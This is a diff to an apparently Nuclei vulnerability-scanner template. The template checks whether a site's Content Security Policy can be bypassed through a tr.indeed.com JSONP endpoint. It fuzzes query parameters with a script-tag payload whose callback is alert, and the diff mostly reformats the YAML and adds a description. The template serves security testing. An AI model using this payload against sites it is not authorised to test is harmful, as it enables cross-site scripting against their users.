@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,indeed-tr,vuln
 
+  description: The website's Content Security Policy (CSP), designed to block malicious code, has a bypass vulnerability. This could allow attackers to inject harmful scripts, potentially compromising user data or website integrity. The IT or web development team should review and update the CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "indeed.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "indeed.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: indeed_tr_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: indeed_tr_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://tr.indeed.com/m/newjobs?q=&l=&ts=1734358724474&callback=alert"></script>'
+  payloads:
+    injection:
+    - '<script src="https://tr.indeed.com/m/newjobs?q=&l=&ts=1734358724474&callback=alert"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "indeed_tr_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "indeed_tr_csp_xss == true"
 # digest: 4a0a00473045022100e90eb7d5defb8528b8745c75b8c7b8c76293b86b66b3081c76538f9e3b10b3f6022008de5be8f59beb2e3a4f5ef079a88155f9732a23fd9968889943776038c5d99d:922c64590222798bb761d5b6d8e72950
